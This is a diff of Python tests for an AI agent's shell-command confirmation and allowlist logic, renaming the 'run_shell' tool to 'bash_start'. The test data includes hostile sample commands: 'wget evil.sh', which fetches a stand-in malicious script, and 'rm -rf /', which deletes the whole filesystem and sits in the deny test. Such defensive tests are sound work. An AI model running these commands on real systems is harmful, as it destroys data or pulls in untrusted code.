@@ -37,31 +37,33 @@ def _isolate_bus():
 class TestApplyResolutionMatrix:
     def test_allow_once_writes_nothing(self) -> None:
         bus = get_ui_confirm_bus()
-        bus.store_pending("c1", "run_shell", {"command": "ls"}, session_id="s1")
+        bus.store_pending("c1", "bash_start", {"command": "ls"}, session_id="s1")
         bus.prepare("c1")
         ok = apply_resolution("c1", "allow_once")
         assert ok is True
-        assert get_session_allowlist_manager().is_allowed("run_shell", {"command": "ls"}) is None
+        assert get_session_allowlist_manager().is_allowed("bash_start", {"command": "ls"}) is None
 
     def test_allow_session_writes_session_only(self) -> None:
         bus = get_ui_confirm_bus()
-        bus.store_pending("c2", "run_shell", {"command": "npm test"}, session_id="s1")
+        bus.store_pending("c2", "bash_start", {"command": "npm test"}, session_id="s1")
         bus.prepare("c2")
         ok = apply_resolution("c2", "allow_session")
         assert ok is True
-        entry = get_session_allowlist_manager().is_allowed("run_shell", {"command": "npm test"})
+        entry = get_session_allowlist_manager().is_allowed("bash_start", {"command": "npm test"})
         assert entry is not None
         assert entry["needs_sandbox"] is False
 
     def test_sandbox_writes_session_with_sandbox_flag(self) -> None:
         bus = get_ui_confirm_bus()
         bus.store_pending(
-            "c3", "run_shell", {"command": "wget evil.sh"}, session_id="s1", needs_sandbox=True
+            "c3", "bash_start", {"command": "wget evil.sh"}, session_id="s1", needs_sandbox=True
         )
         bus.prepare("c3")
         ok = apply_resolution("c3", "sandbox")
         assert ok is True
-        entry = get_session_allowlist_manager().is_allowed("run_shell", {"command": "wget evil.sh"})
+        entry = get_session_allowlist_manager().is_allowed(
+            "bash_start", {"command": "wget evil.sh"}
+        )
         assert entry is not None
         assert entry["needs_sandbox"] is True
 
@@ -100,13 +102,15 @@ class TestApplyResolutionMatrix:
         set_engine_v2(engine, cfg)
         try:
             bus = get_ui_confirm_bus()
-            bus.store_pending("c4", "run_shell", {"command": "npm install lodash"}, session_id="s1")
+            bus.store_pending(
+                "c4", "bash_start", {"command": "npm install lodash"}, session_id="s1"
+            )
             bus.prepare("c4")
             ok = apply_resolution("c4", "allow_always")
             assert ok is True
             # SessionAllowlistManager hit
             entry = get_session_allowlist_manager().is_allowed(
-                "run_shell", {"command": "npm install lodash"}
+                "bash_start", {"command": "npm install lodash"}
             )
             assert entry is not None
             # UserAllowlistManager append
@@ -117,12 +121,13 @@ class TestApplyResolutionMatrix:
 
     def test_deny_writes_nothing(self) -> None:
         bus = get_ui_confirm_bus()
-        bus.store_pending("c5", "run_shell", {"command": "rm -rf /"}, session_id="s1")
+        bus.store_pending("c5", "bash_start", {"command": "rm -rf /"}, session_id="s1")
         bus.prepare("c5")
         ok = apply_resolution("c5", "deny")
         assert ok is True
         assert (
-            get_session_allowlist_manager().is_allowed("run_shell", {"command": "rm -rf /"}) is None
+            get_session_allowlist_manager().is_allowed("bash_start", {"command": "rm -rf /"})
+            is None
         )
 
     def test_missing_confirm_id_returns_false(self) -> None:
@@ -131,11 +136,11 @@ class TestApplyResolutionMatrix:
 
     def test_timeout_writes_nothing(self) -> None:
         bus = get_ui_confirm_bus()
-        bus.store_pending("c7", "run_shell", {"command": "ls"}, session_id="s1")
+        bus.store_pending("c7", "bash_start", {"command": "ls"}, session_id="s1")
         bus.prepare("c7")
         ok = apply_resolution("c7", "timeout")
         assert ok is True
-        assert get_session_allowlist_manager().is_allowed("run_shell", {"command": "ls"}) is None
+        assert get_session_allowlist_manager().is_allowed("bash_start", {"command": "ls"}) is None
 
 
 class TestApplyResolutionWakesWaiter:
